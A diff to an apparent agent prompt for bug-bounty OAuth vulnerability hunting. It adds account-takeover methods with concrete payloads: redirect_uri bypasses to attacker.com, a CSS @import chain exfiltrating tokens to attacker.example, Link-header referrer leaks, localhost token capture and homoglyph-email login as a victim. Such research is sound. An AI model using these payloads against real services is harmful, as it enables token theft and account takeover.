@@ -1,5 +1,5 @@
 ---
-description: OAuth 2.0 / OpenID Connect / OAuth 1.0a hunter. Redirect URI bypass (prefix/suffix match, path traversal, pseudo-protocols javascript:/data:, IDN homograph, double-encoded hash), state/nonce CSRF, OAuth 1.0a state-less login CSRF (oauth_token/oauth_verifier replay) and non-constant-time signature timing oracle, consent-screen CSRF and double-clickjacking, token leakage via Referer and landing-page sinks, race-condition token redemption (revocation bypass), bearer reuse on pooled connections (CVE-2022-22576 class), implicit flow weaknesses, token-exchange SSRF via Host header, crossdomain.xml token theft, signed-dashboard arbitrary-subdomain redirect, OAuth error-path debug-page disclosure, mobile logcat/deep-link leaks.
+description: OAuth 2.0 / OpenID Connect / OAuth 1.0a hunter. Redirect URI bypass (prefix/suffix match, path traversal, pseudo-protocols javascript:/data:, IDN homograph, double-encoded hash), dual-parser URL confusion (backend vs browser): loopback/native-app redirect_uri trust (gcloud-style http://localhost:PORT), IPv6 double-@ userinfo delimiter differential (backend splits on first @, Chrome uses last) → first-party app impersonation + stealth token leak, state/nonce CSRF, OAuth 1.0a state-less login CSRF (oauth_token/oauth_verifier replay) and non-constant-time signature timing oracle, consent-screen CSRF and double-clickjacking, token leakage via Referer and landing-page sinks, race-condition token redemption (revocation bypass), bearer reuse on pooled connections (CVE-2022-22576 class), implicit flow weaknesses, token-exchange SSRF via Host header, crossdomain.xml token theft, signed-dashboard arbitrary-subdomain redirect, OAuth error-path debug-page disclosure, mobile logcat/deep-link leaks. Google GSI/FedCM flows (postMessage token delivery via /gsi/transform, FedCM vs non-FedCM, Authorized origins vs redirect-URI whitelist duality, login_uri SDK switch, auto_select zero-interaction reauth) and localhost-origin whitelisting on live clients (mobile local-webserver captures location.hash/search, prompt omission — Web3Auth/Slush/Kukai class). CSS-exfil token landing (no XSS): redirect_uri set to a DOMPurify-protected page (default config passes <style>) that reflects query strings into a third-party script src (Google Ads viewthroughconversion sandbox appends %26auth_token%3DTOKEN) → html:has(script[src*="token=..."]) matchers + sequential import chaining (@import blocks until /leak, two-char prefix rounds) + :is(div) specificity ladder exfiltrate the token with zero JavaScript (Voorivex, 2 × $4850). IdP email trust (0-click login): the app identifies accounts by the email claim the provider returns; a puny-coded/homoglyph claim (GitLab IdP delivers it; Google safe) resolved under a casting MySQL collation maps to the victim's row → attacker logs in as victim (Voorivex). Referrer-policy token leak (flow diversion): land the code/token on an in-scope page with limited HTMLi (DOMPurify over-trust keeps img/style/meta) via redirect_uri traversal (legitimate.com/callback/../page?param=...) or SSO flow disruption; the default policy sends only the origin Referer for subresources (bare img = dead end), but referrerpolicy="unsafe-url" — injected as an attribute or carried by a Link preload response header, which Chrome applies to sub-resource requests — delivers the full URL including the authorization code to the attacker logger (Voorivex).
 mode: subagent
 permission:
   read: allow
@@ -158,12 +158,15 @@ OAuth vulnerabilities are among the highest-value bug classes in web security be
 - **Multi-tenant SaaS platforms** (GitLab, Reddit-scale apps) where one OAuth flaw hits millions of accounts
 - **Gaming/entertainment platforms** with federated login (Rockstar, Oculus) — often security-immature teams
 - **Enterprise SSO connectors** — critical infrastructure, high severity payouts
+- **Google Sign-In (GSI) relying parties** — FedCM/postMessage token delivery with independent Authorized-origins whitelists; a `localhost` entry left on a LIVE client_id + one malicious installed app = zero-interaction ATO (Web3Auth mobile SDK, Slush Wallet, Kukai Wallet class)
 
 **Asset types that pay most:**
 - OAuth authorization endpoints (`/oauth/authorize`, `/connect/authorize`)
 - Token exchange endpoints (`/oauth/token`)
 - Mobile deep link handlers (`push_notification_webview`, custom scheme URIs)
 - Social login callback handlers (`/auth/callback`, `/oauth/callback`)
+- Pages that reflect query strings into third-party `<script src>` (Google Ads viewthroughconversion sandboxes) — registerable as `redirect_uri` landing pads where a surviving `<style>` injection (DOMPurify default) exfiltrates `auth_token` via CSS import-chain, zero JS (Voorivex)
+- **Limited-HTMLi auth landing pads** — pages whose sanitizer keeps only `<img>`/`<style>`/`<meta>` (DOMPurify over-trust: "no script can't run"); reach them with `code`/`token` still in the URL (redirect_uri traversal or flow disruption) and leak via `referrerpolicy="unsafe-url"` (attribute or `Link` response header) or CSS exfil — the same surface hunt-html-injection classifies
 
 **Typical payouts:** $500–$20,000+ depending on program; account takeover findings often hit max bounty.
 
@@ -202,6 +205,7 @@ Set-Cookie: oauth_state=
 Set-Cookie: oauth_redirect_uri=          ← redirect_uri carried in a COOKIE (Greenhouse)
 WWW-Authenticate: Bearer
 Content-Type: application/json (with access_token in body)
+Link: <https://attacker/log>; rel="preload"; as="image"; referrerpolicy="unsafe-url"   ← Chrome applies this policy to sub-resource requests → full Referer incl. code/token
 ```
 
 ### Flash crossdomain.xml Signals (legacy token-theft surface)
@@ -238,6 +242,12 @@ intent://
 - **OAuth 1.0a stacks**: Phabricator, Twitter login (pre-2.0), Fabric/Digits, respond.ly — NO `state` param exists; callback/verifier params are the CSRF surface
 - **Consent/authorize step** that POSTs (`POST /oauthAuthorize`) — test for missing Origin/CSRF token (consent-step CSRF) and double-clickjacking on the Authorize button
 - **Token-exchange endpoints that reconstruct their token URL from the `Host` header** (GitLab Jira `/oauth/access_token`) — blind SSRF surface
+- **Google Sign-In script** `https://accounts.google.com/gsi/client` loaded in the page = GSI flow (token via postMessage, not redirect_uri); note `auto_select: true` (zero-interaction reauth) and `login_uri` (switches GSI to redirect_uri validation)
+- **Google Cloud Console config visible in JS**: `client_id` + Authorized origins / Authorized redirect URIs — any `http://localhost` / `http://127.0.0.1` entry on a LIVE client_id = localhost-whitelist ATO surface (mobile: attacker app binds localhost)
+- **Login with GitLab button** — GitLab IdP is confirmed to deliver puny-coded/homoglyph emails to relying apps (Google delivers safely; Apple/Facebook untested); if the app keys accounts by that email under a casting collation, the button is a 0-click login-as-victim surface
+- **Email-keyed account mapping + casting DB collation** — app looks users up by the IdP email claim with MySQL default `*_ci` settings (fuzz equality with `SELECT %s = 'a'`); identity confusion / homoglyph login follows
+- **Limited-HTMLi reflections (DOMPurify profile keeping only `<img>`/`<style>`/`<meta>`)** — over-trusted as harmless; if reachable with `code`/`token` in the URL (registerable/directable landing pad) they are a token-leak surface via Referer-policy override or CSS exfil
+- **`Link` response headers carrying `referrerpolicy=`** on any resource the landing page fetches — Chrome resolves `Link` preload on sub-resource requests and applies the embedded policy (full-Referer token leak)
 
 ---
 
@@ -259,6 +269,14 @@ OAuth 1.0a has **no `state` parameter** — this is the defining security differ
 
 Attack shape: attacker completes their own request-token flow, captures `oauth_token`+`oauth_verifier`, and sends the victim `/auth/login/<provider>?oauth_token=ATT&oauth_verifier=ATT` → victim's session links to the attacker's identity (login CSRF). Detection: does the authorize step bind the request token to the initiating session? Is there any CSRF value bound into `oauth_callback`?
 
+### Google Sign-In (GSI) flows — postMessage vs redirect, FedCM vs not
+The GSI (new) flow delivers the token via `postMessage`, NOT `redirect_uri`; the old flow uses `redirect_uri`. They are configured against TWO independent whitelists in the Google Cloud Console — **Authorized origins** (GSI) and **Authorized redirect URIs** (old flow):
+- **GSI non-FedCM**: RP opens popup/iframe to `accounts.google.com/o/oauth2/v2/auth` (`client_id`, `origin`) → consent → redirect to `accounts.google.com/gsi/transform` → token postMessage'd to the RP after SYN/ACK.
+- **GSI FedCM**: FedCM API authenticates via CORS requests to the IdP; returning users can be auto-reauthenticated (FedCM auto-reauthentication, preconditions apply).
+- **Old flow**: validated `redirect_uri` → token in query params or `location.hash`.
+- Verification points: GSI checks the `origin` query param in `/oauth2/v2/auth` (or CORS to the IdP); old flow checks `redirect_uri` against the redirect whitelist. Setting `login_uri` in the SDK switches GSI to redirect_uri validation.
+- Security consequence: an origin allowed for GSI (e.g. `http://localhost`) is a full token-receiving surface even when the redirect whitelist is locked down — and vice versa.
+
 ---
 
 ## Step-by-Step Hunting Methodology
@@ -277,8 +295,9 @@ Attack shape: attacker completes their own request-token flow, captures `oauth_t
 3. **Test `redirect_uri` validation (highest yield)**
    - Try exact host bypass: `redirect_uri=https://legit.com.evil.com`
    - Try path traversal: `redirect_uri=https://legit.com/callback/../../../evil`
-   - Try open redirects on the legitimate domain first, then chain into OAuth
    - Try parameter pollution: `redirect_uri=https://legit.com&redirect_uri=https://evil.com`
+   - **Dual-parser / loopback fuzz** (native-app client_ids only): if the app uses `redirect_uri=http://localhost:PORT` (gcloud CLI, desktop clients, mail apps), the backend parses and compares the URI while the browser navigates to it — two different parsers. Substitute loopback aliases (`127.0.0.1`, `[::1]`) to confirm real parsing (vs a regex). Then fuzz IPv6 double-`@` userinfo (`http://[::1]@[::1]@attacker.com/`): backend splits on first `@` → host `[::1]` (passes loopback allowlist); Chrome splits on last `@` → navigates to attacker.com with the auth code. Also try first-party `client_id`s (Cloud SDK, Drive Desktop, Firebase CLI) — they request high-risk scopes and (historically) skip the third-party apps consent listing → stealth backdoor.
+
    - Try encoded characters: `%2F`, `%40`, `%23` to confuse parsers
 
    **Burp wiring:** Fire each redirect_uri bypass via `burp_send_http1_request()` and inspect the response for a `Location:` header pointing to your attacker domain or a `code=` parameter leaking in the redirect. Save confirmed bypasses with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="oauth-redirect-bypass")`.
@@ -300,6 +319,8 @@ Attack shape: attacker completes their own request-token flow, captures `oauth_t
 7. **Hunt referrer leakage**
    - After OAuth callback with tokens in URL fragment or query, check if any on-page resources (images, scripts, iframes) receive the full `Referer` header
    - Look specifically at language switchers, analytics calls, social share buttons triggered post-auth
+   - Default policy is a false lead: browsers send only the ORIGIN `Referer` on subresource fetches — a bare `<img src=//you>` landing on your server proves nothing (documented dead end)
+   - Force the full referrer: inject `referrerpolicy="unsafe-url"` on the leaking element, or find a response whose HTTP `Link` header sets `<...>; rel="preload"; as="image"; referrerpolicy="unsafe-url"` — Chrome resolves `Link` on sub-resource requests and applies the policy → full URL including `code`/`token` arrives at your logger
 
 8. **Test mobile deep links**
    - For Android: craft malicious intent URIs that redirect the OAuth webview to attacker-controlled URLs
@@ -334,7 +355,32 @@ Attack shape: attacker completes their own request-token flow, captures `oauth_t
     - GET-vs-POST: is the IdP email-verify interstitial enforced only on the GET authorize page, not the POST handler? Replay the POST with a leaked CSRF token → code issued for an unverified-email account
     - Pre-registration ATO: can an attacker sign up with the victim's UNVERIFIED email, then the victim's later OAuth login claims the pre-created account (bypassing verification)? Detection: does OAuth login enforce completed email verification and notify the owner that a password-holder exists?
 
-16. **Verify and document**
+16. **Test localhost / development-origin whitelisting on a live client**
+    - Extract `client_id` from page JS; check whether Authorized origins / Authorized redirect URIs (or the GSI origin check) accept `http://localhost` / `http://127.0.0.1` on the PRODUCTION client
+    - Old flow: run a local webserver, launch the authorize URL with `redirect_uri=http://localhost:PORT` and NO `prompt` param (already-logged-in victim skips interaction) → capture token from `location.hash` / `location.search`
+    - GSI: same localhost origin + `auto_select: true` + `google.accounts.id.prompt()` → automatic reauthentication with zero user interaction
+    - Mobile prerequisite: any installed app can bind localhost — the misconfig is a sandbox escape from the app sandbox to the web account
+    - Report the fix: localhost absent from live clients; separate staging client_id whose tokens production rejects
+
+17. **Test CSS-exfil token landing (no XSS required)**
+    - Find a reflection point that allows CSS injection: DOMPurify default config passes `<style>` (not an XSS vector → not stripped), or the reflection filters angle brackets out of a `<style>` echo
+    - Check for query-string append into third-party script src: Google Ads `viewthroughconversion` sandboxes append the request query string (`?name=canary` → `src="...%26name%3Dcanary"`) — that is the selector oracle (`html:has(script[src*="auth_token=49"])`)
+    - Register the reflecting path as `redirect_uri` (inline `<style>` smuggled through the flow with double-encoding if needed) → victim lands `?auth_token=TOKEN` → `%26auth_token%3DTOKEN` inside the ad-script src
+    - Exfil via sequential import chaining: `@import url(https://attacker/next)` blocks until `/leak` fires; two-char prefix rounds recurse over charset `0-9a-f` (or `0-9a-z-`, 36 chars UUID-like); add **one `:is(div)` per round** so later rules outrank earlier (specificity ladder)
+    - Precondition: `style-src` permits the attacker stylesheet (or a same-origin sink); no XSS, no script-src bypass needed — this works even where JS is fully blocked
+18. **Test IdP email trust — homoglyph/puny-code claim (0-click login)**
+    - Preconditions: the app identifies accounts by the email claim the provider returns, and its lookup uses a casting collation (MySQL default `*_ci` treats many homoglyphs as equal to ASCII — fuzz with `SELECT %s = 'a'` over `range(0, 0x10ffff + 1)` using the app's collation)
+    - Provider matrix: GitLab IdP confirmed to deliver puny-coded/homoglyph emails to the app; Google delivers safely; Apple/Facebook untested — if the app shows "Login with GitLab", test that first
+    - Attack: own an IdP account whose email is the homoglyph of the victim's address (the IdP/SMTP treat it as a distinct mailbox) → complete "Login with \<provider\>" → the app's query casts the claim onto the victim's row → session issued as the victim, zero victim interaction
+    - Variant: apply the same substitution through the provider's callback URL parameters (redirect-variant of the chain)
+    - Also test any email-keyed identity mapping: account linking, invite acceptance, magic-link login
+19. **Test flow diversion onto a limited-HTMLi landing pad (referrer-policy leak)**
+    - Shape: a `redirect_uri` of the form `https://legitimate.com/callback/../page?param=LIMITED_HTML_HERE` — provider leniency ladder: Google rejects any change; some allow a trailing slash; some only validate the domain name (lenientest = easiest target; cross-ref the prefix-match table above)
+    - Diversion: when `redirect_uri` is pinned, disrupt the OAuth/SSO flow so the victim lands on an in-scope page with limited HTMLi (DOMPurify over-trust commonly keeps `<img>`/`<style>`/`<meta>` only) with `code`/`token` still in the URL
+    - Leak: bare `<img src=//you>` → origin-only Referer, NO token (the classic false lead). Full token requires `referrerpolicy="unsafe-url"` — injected attribute, or a `Link` preload response header Chrome applies to sub-resource requests — or a `<style>` CSS-exfil chain (step 17)
+    - Verify: your collector's log line must contain `code=`/`token=`; then exchange before expiry
+
+20. **Verify and document**
     - Confirm state is not validated → CSRF to account link
     - Confirm token lands on attacker domain → session theft
     - Confirm email verification skippable → auth bypass
@@ -350,6 +396,8 @@ Attack shape: attacker completes their own request-token flow, captures `oauth_t
 https://evil.com#legit.com
 https://legit.com.evil.com
 https://legit.com@evil.com
+https://attacker.com%bf:@benign.com    # invalid-byte userinfo — layers disagree on host extraction
+https://attacker.com\@benign.com       # backslash: WHATWG treats '\' as '/' (host=attacker), naive validators read benign.com
 
 # Path traversal
 https://legit.com/oauth/callback/../../redirect?url=https://evil.com
@@ -363,6 +411,16 @@ https://legit.com/logout?next=https://evil.com
 # URL encoded slashes
 https://legit.com%2F@evil.com
 https://legit.com%252F..%252F..evil.com
+
+# Dual-parser / loopback confusion (native apps: gcloud, Drive Desktop, Firebase CLI)
+# Loopback redirect_uri is trusted for native clients. Backend parser vs browser parser
+# differential on IPv6 double-@ userinfo:
+#   backend splits on FIRST @ → host = [::1] (loopback, passes)
+#   Chrome  splits on LAST  @ → host = attacker.com (token lands there)
+http://[::1]@[::1]@attacker.com/
+http://[0:0:0:0:0:ffff:128.168.1.0]@[0:0:0:0:0:ffff:127.168.1.0]@attacker.com/
+# Also fuzz: alternate IPs (::ffff:127.0.0.1, 2130706433, 0177.0.0.1), userinfo@,
+# CRLF %0D%0A, very-long userinfo, DNS suffix 127.0.0.1.attacker.com, ?/@/# pollution
 ```
 
 ### State CSRF Test
@@ -544,6 +602,73 @@ https://partners.shopify.com/install_app?install_app[Select%20a%20store]=$$.mysh
 ```
 Attackers register the arbitrary store subdomain, receive the signed redirect, and harvest the OAuth exchange. Hunt: any dashboard flow where the "selected store/app" param is echoed into a signed `Location:`.
 
+### Localhost origin/redirect whitelist → mobile ATO (GSI + old flow)
+```bash
+# 1) Old OAuth flow — attacker's local webserver captures the token (app on victim device)
+#    Launch (omit prompt= → no interaction if victim is logged into Google):
+#    https://accounts.google.com/o/oauth2/v2/auth?client_id=LIVE_CLIENT_ID&redirect_uri=http://localhost:3000&response_type=token&scope=openid+email
+#    Local server serves: <script>document.body.innerText = location.hash;</script>
+#    → access_token/id_token in location.hash (or location.search for query delivery)
+
+# 2) GSI — zero-interaction auto-reauth against the localhost origin
+#    page loads https://accounts.google.com/gsi/client, then:
+google.accounts.id.initialize({ client_id: LIVE_CLIENT_ID, callback: c => send(c.credential), auto_select: true });
+google.accounts.id.prompt();   # FedCM/GSI auto-reauthentication — no chooser, no click
+# auto_select skips the account chooser; victim only needs an active Google session
+```
+
+```html
+<!-- CSS-exfil landing chain (Voorivex pattern) — token theft with zero JavaScript -->
+<!-- 1) Confirm CSS injection on the reflection point (DOMPurify default allows <style>):
+       DOMPurify.sanitize("<b></b><style>body{background:black}</style>") → style survives -->
+<!-- 2) Confirm the append gadget: open page?name=canary → ad script src gains %26name%3Dcanary -->
+<!-- 3) Chain as OAuth redirect_uri (inline style double-encoded through the flow): -->
+https://auth.target/login?redirect_uri=https://target/add-group/G/add&%253Cstyle%253Ebody{background-color:black;}%253C%2Fstyle%253E
+<!-- 4) Victim arrives: .../add?auth_token=TOKEN → src="...%26auth_token%3DTOKEN" -->
+<style>@import url(https://attacker.example/start);</style>
+<!-- Exploit server (blocking chain, from @d0nutptr):
+     /start & /next: html:has(script[src*="auth_token=49"]) div:is(div){background:url(https://attacker.example/leak?chars=49)!important;display:block!important}
+     /leak?chars=49 → records pair, unblocks /next → next round: four-char prefixes,
+     div:is(div):is(div) — one :is(div) per round (specificity ladder) — until 36 chars. -->
+```
+
+### IdP email trust — homoglyph/puny-code login (GitLab-IdP pattern, Voorivex)
+```bash
+# Preconditions: app logs users in by the IdP-returned email claim AND the user lookup
+# runs under a casting collation (MySQL *_ci: odd-à = a). GitLab IdP delivers puny-coded/
+# homoglyph emails; Google delivers safely; Apple/Facebook untested.
+# 1) Attacker owns a GitLab account whose email is the homoglyph of victim@target.com
+# 2) Victim's app: "Login with GitLab" -> callback -> app queries WHERE email = <claim>
+# 3) MySQL casts the claim onto victim@target.com -> attacker receives the victim's session
+curl -s -c cookies.txt "https://target.com/auth/gitlab/callback?code=ATTACKER_OWNED_CODE"
+# Same substitution also rides the provider's callback URL parameters (redirect-variant).
+# Fuzzer for the app's collation: SELECT %s = 'a' AS is_equal over range(0, 0x10ffff+1)
+```
+
+### Referrer-policy override / flow diversion (limited-HTMLi landing, Voorivex)
+```bash
+# 1) redirect_uri shape — land the token on a page with limited HTMLi
+#    provider leniency ladder: Google = no change allowed; some = trailing slash;
+#    some = domain-only validation (most lenient)
+https://oauth-provider.com/oauth/authorize?response_type=code&client_id=APP&\
+redirect_uri=https://legitimate.com/callback/../page?param=LIMITED_HTML_HERE&\
+scope=openid%20profile%20email&state=RANDOM_STATE
+
+# 2) NEGATIVE RESULT (do not report): bare <img> with no referrerpolicy
+#    → only "Referer: https://legitimate.com" (origin) reaches the attacker
+#    curl -s http://you/1.jpg   # inspect Referer — origin-only = dead end
+
+# 3) FULL LEAK — force referrerpolicy="unsafe-url" on the fetch:
+#    a) injectable attribute:  <img src=//you/1.jpg referrerpolicy="unsafe-url">
+#    b) Link response header (Chrome applies it to sub-resource requests;
+#       test-bed by @slonser_):
+#       GET /image.jpg → Link: <https://attacker/log>; rel="preload"; as="image"; referrerpolicy="unsafe-url"
+curl -sI https://legitimate.com/some-image.jpg | grep -i '^link:'
+
+# 4) collector: grep the logged Referer for code= / token=
+grep -E 'code=|token=' /var/log/collector.log
+```
+
 ---
 
 ## Common Root Causes
@@ -583,6 +708,16 @@ Attackers register the arbitrary store subdomain, receive the signed redirect, a
 17. **Permissive Flash `crossdomain.xml` sharing the OAuth authorize directory** — `allow-access-from="*"` + Flash directory-inheritance semantics → cross-origin token read (Vimeo, WordPress.com).
 
 18. **Consent screen misrepresents granted scope** — UI declares less than actually issued (Twitter DM leak via leaked official keys); **token logged to Android logcat** by SDKs readable by any installed app (Fabric, Coinbase); **OAuth client without SSL pinning** → MITM token theft (Twitter iOS).
+
+19. **Loopback / native-app `redirect_uri` validated by a different URL parser than the browser** — desktop CLIs (gcloud, Drive/Firebase desktop, mail apps) whitelist `http://localhost`/`127.0.0.1`/`[::1]`. Backend (Go/Java/Python url parser) and browser (WHATWG) disagree on malformed userinfo: double-`@` IPv6 forms (`http://[::1]@[::1]@attacker.com/`) — backend uses first `@` as delimiter (host = loopback, passes); Chrome uses last `@` (host = attacker). Token/code leaks to attacker while both the victim and the authorization server believe a legitimate first-party app login happened. First-party client_ids also skip third-party-app visibility and can request privileged scopes (Google Cloud ATO, high-severity bounty).
+
+20. **`localhost` / development origins whitelisted on a LIVE OAuth client** — developers add `http://localhost` (or `127.0.0.1`) to Authorized origins / Authorized redirect URIs for local testing and ship the same client_id to production. On mobile, any installed app can bind localhost and run a local webserver → the live client's OAuth token is delivered into the attacker app's process (sandbox escape to another system). Old flow: capture `location.hash`/`location.search` (omit `prompt` so logged-in victims skip interaction); GSI: `auto_select: true` + `google.accounts.id.prompt()` → FedCM/GSI automatic reauthentication with zero interaction. The GSI Authorized-origins whitelist and the legacy redirect whitelist are checked independently — locking one does not fix the other. Fix: separate staging client_id with no production validity; never allow localhost on live clients (OtterSec class: Web3Auth mobile SDK, Slush Wallet, Kukai Wallet, other web3 platforms — all coordinated fixes).
+
+21. **Token landing on a reflect-heavy page + surviving CSS injection** — the OAuth `redirect_uri` (or any post-auth landing) reflects `?auth_token=`/`?code=` into a third-party script URL (Google Ads `viewthroughconversion` sandboxes append the query string as `%26auth_token%3DTOKEN`), and the page's sanitizer (DOMPurify default) still permits `<style>` → `html:has(script[src*=...])` selectors + sequential import chaining (`@import` blocking, two-char prefix recursion) + `:is(div)` specificity ladder exfiltrate the token with zero JavaScript — defeating script-blocking CSP. Lineage: Frans Rosen Dirty-dance (sandbox holding the OAuth token). Fix: don't land tokens on reflect-heavy pages; strip query strings from third-party script URLs; disable `<style>` on authenticated landing pages; exact `redirect_uri` path pinning.
+
+22. **IdP email claim trusted under a casting collation** — the app signs users in by the email the provider returns; if the IdP delivers a puny-coded/homoglyph variant (GitLab IdP confirmed; Google delivers safely; Apple/Facebook untested) and the user lookup runs under a MySQL default collation that casts odd chars to ASCII, the claim resolves to the VICTIM's row and the attacker receives the victim's session — 0-click ATO from a "Login with GitLab" button. Same cross-layer identity disagreement as the forgot-password homoglyph swap (hunt-forgot-password Root Cause 13; SMTP/IdP ≠ DB collation). Fix: normalize + strict-validate the email claim (ASCII/IDNA), match identity on a non-casting collation or a verified-email table with exact comparison, or key accounts by the immutable `sub` rather than email. Variant: the same substitution carried through the provider's callback URL parameters.
+
+23. **Token-bearing landing + referrer policy left at safe-by-default** — the default policy only sends the ORIGIN `Referer` on subresource requests, so a limited-HTMLi `<img>` pointing at the attacker leaks nothing (the documented false lead). The leak materializes when (a) the element/page sets `referrerpolicy="unsafe-url"`, (b) a CSS-exfil chain runs (Root Cause 21), or (c) Chrome resolves an HTTP `Link` preload response header on a sub-resource request and applies its embedded `referrerpolicy="unsafe-url"` — the full URL (including `code`/`token`) is then sent cross-origin. Reached by diverting the OAuth/SSO flow onto an in-scope limited-HTMLi page (`redirect_uri=.../callback/../page?param=` or flow disruption) exploiting provider redirect_uri leniency (domain-only validation) plus DOMPurify over-trust. Fix: exact-path `redirect_uri`; strip `code`/`token` from landing URLs server-side; strict `Referrer-Policy` header on auth pages; never accept `referrerpolicy` from `Link` headers on sensitive referrers.
 
 ---
 
@@ -701,6 +836,7 @@ OIDC and SAML SSO share one dangerous surface: **the element the server signs, t
 ## Bypass Techniques
 
 ### Exact-match `redirect_uri` whitelist
+- **Loopback dual-parser (IPv6 double-@)** — when the client is a native/desktop app whose `redirect_uri` is loopback-allowed: craft `http://[::1]@[::1]@attacker.com/`. Backend parser takes first `@` → host `[::1]` (allowlisted); browser takes last `@` → attacker.com receives the code. IPv4 `http://127.0.0.1@127.0.0.1@attacker.com` usually fails (parsers agree on IPv4) — **IPv6-only differential**. Confirm by substituting `127.0.0.1`/`[::1]` for `localhost` in the original redirect_uri: if validation still passes, real parsing is happening (not a naive regex). Blackbox-fuzz alternate IP notations, userinfo, CRLF, long userinfo, DNS-suffix, `?`/`#`/`&` pollution around `@`.
 **Bypass:** Find an open redirect on the whitelisted domain itself, then use that URL as the redirect_uri. The OAuth server validates the registered domain ✓, but the open redirect bounces the code/token to attacker.
 ```
 redirect_uri=https://legit.com/logout?next=https://evil.com
@@ -735,6 +871,12 @@ redirect_uri=https://legit.com/logout?next=https://evil.com
 ### Implicit flow email binding
 **Bypass:** In implicit flow (`response_type=token`), after the redirect delivers the access token in the URL fragment, the callback page often makes a POST request with the token and user profile data (including email). Intercept this POST and change the `email` field to the victim's email before forwarding. If the server trusts the email from the POST body without re-validating against the token's identity claims, the session is created with the victim's email → ATO.
 
+### IdP email claim homoglyph (puny-code) trust
+**Bypass:** No request tampering needed — the provider itself delivers the homoglyph. Own an IdP account whose email is the puny-coded/homoglyph variant of the victim's address (GitLab accepts it as a distinct mailbox; GitLab IdP then returns it to the app). The app's user lookup under a casting collation (`*_ci`) maps the claim onto the victim's row → login as victim. Detection: complete "Login with \<provider\>" and inspect which account the session lands on; fuzz the app's collation (`SELECT %s = 'a'`) to know which chars to abuse. Same primitive on any email-keyed mapping (linking, invites, magic links) and via the provider's callback URL params.
+
+### Referrer-policy override on the leak path (Link header / unsafe-url)
+**Bypass:** The default policy hides the token (origin-only Referer on subresources) — the classic dead end. Override it: (1) inject `referrerpolicy="unsafe-url"` on the attacker-bound element when the limited-HTMLi context allows attributes; (2) when only `src` resolves, serve that resource yourself and answer `Link: <https://attacker/log>; rel="preload"; as="image"; referrerpolicy="unsafe-url"` — Chrome resolves `Link` on sub-resource requests (intentional behavior) and applies the policy to the follow-up request, delivering the full URL; (3) with no attribute/header control, fall back to the `<style>` CSS-exfil chain (Root Cause 21). Pair with the `redirect_uri=.../callback/../page?param=` diversion shape and provider leniency (domain-only redirect validation).
+
 ### OAuth 1.0a — no state to bind
 **Bypass:** The request token itself is the CSRF primitive. Replay a captured `oauth_token`/`oauth_verifier` pair in the victim's browser to log them into the attacker's account. Countermeasure (documented in the Phabricator reports): bind a CSRF value as an extra parameter inside `oauth_callback`.
 
@@ -758,6 +900,9 @@ redirect_uri=https://legit.com/logout?next=https://evil.com
 
 ### OAuth error page / callback param XSS
 **Bypass:** OAuth error fallback endpoints (`/oauth2/fallbacks/error` with `error`/`error_description`/`error_hint`), mobile "back to app" pages (`redirect_to`), and OAuth 1.0a `oauth_callback` reflect unsanitized → store/elevate via XSS. Use JS unicode-escape (`co\u006efirm`) inside on-event attributes to defeat literal string matching.
+
+### `localhost` whitelist / dev-origin bypass (GSI + legacy)
+**Bypass:** the Authorized-origins list (GSI) and Authorized-redirect-URIs list (legacy) are validated independently and independently from runtime context — a `http://localhost` entry trusted for testing is trusted in production, and fixing one whitelist never fixes the other. Mobile: install permission is enough — bind localhost, serve a capture page, launch the authorize URL with `redirect_uri=http://localhost:PORT` (legacy) or run the GSI flow from the localhost origin with `auto_select: true`. Omit `prompt=` so an already-authenticated victim never sees a consent screen. Same hygiene applies to CORS configs still listing `http://localhost` (cross-reference hunt-cors: strip ALL http:// origins including localhost).
 
 ## Auth Helper
 
@@ -804,6 +949,21 @@ The authorization code is single-use but the check is not atomic. The attacker f
 ### Scenario 6: Consent Double-Clickjacking → Silent App Authorization (WakaTime pattern)
 The OAuth consent page has proper `X-Frame-Options` and CSP `frame-ancestors`, so classic iframe clickjacking fails. The attacker instead opens the authorize URL in a new tab and overlays their own "Double Click" button. The victim's first click closes the attacker tab (via `window.close` on a popup the attacker opened), and the second click lands directly on the Authorize button. The attacker's pre-registered app (redirect_uri → `webhook.site` collector) receives the authorization code, and the attacker exchanges it for an access token with `read_orgs,write_orgs` scope — silently granting a malicious app full access to the victim's organizations.
 
+### Scenario 7: Loopback dual-parser ATO via first-party desktop app (Google Cloud pattern)
+Victim runs (or is told to run) `gcloud auth login`-style flow — or attacker sends a crafted authorize URL using the official Cloud SDK `client_id`. The authorize URL's `redirect_uri` is the IPv6 double-`@` form `http://[::1]@[::1]@attacker.com/`. Google's backend parser splits on the first `@`, sees host `[::1]` (loopback, trusted for native apps), and issues the consent screen for the legitimate "Google Cloud SDK" client (high-privilege scopes, not listed under third-party apps). Chrome splits on the last `@`, navigates the browser to `attacker.com` with the authorization code in the query string. Attacker exchanges the code → access (+refresh) token → unrestricted API access on the victim's account. Stealth: official first-party apps historically did not appear on the user's "Third-party apps & services" page → long-term invisible backdoor. Same class hit Google Drive Desktop, Firebase Desktop Client, Windows Mail. Fix: single canonical URL parser for validate-then-redirect; reject multi-`@` userinfo; bind native-app redirects to session/PKCE.
+
+### Scenario 8: Localhost whitelist on a live client → zero-interaction mobile ATO (Web3Auth/Slush/Kukai pattern, OtterSec)
+A web3 platform's production Google client_id whitelists `http://localhost` in Authorized origins / Authorized redirect URIs (carried over from the dev setup). An attacker ships a malicious Android app that (a) starts a local webserver on port 3000 and (b) opens the Google authorize URL for the platform's LIVE `client_id` with `redirect_uri=http://localhost:3000` and no `prompt` param. The victim — already logged into Google — never sees a consent screen; the token lands in `location.hash` and the capture page reads it. On the GSI variant, the app loads `accounts.google.com/gsi/client` from the localhost origin with `auto_select: true` and calls `prompt()` → FedCM/GSI automatic reauthentication issues the credential with zero interaction. Result: ATO of the platform account with zero user interaction — a malicious installed app escaping its sandbox to attack a different system (the web account). Reported to the Web3Auth mobile SDK, Slush Wallet, Kukai Wallet and other web3 platforms; each responded and shipped fixes. Fix: no localhost on live clients; a separate staging client_id whose tokens production rejects. Lesson: the GSI Authorized-origins whitelist and the legacy redirect-URI whitelist are independent gates — audit BOTH against the live client, and treat any development origin on production config as an ATO primitive.
+
+### Scenario 9: CSS exfiltration of OAuth token via ad-script append gadget (Voorivex pattern, 2 × $4850)
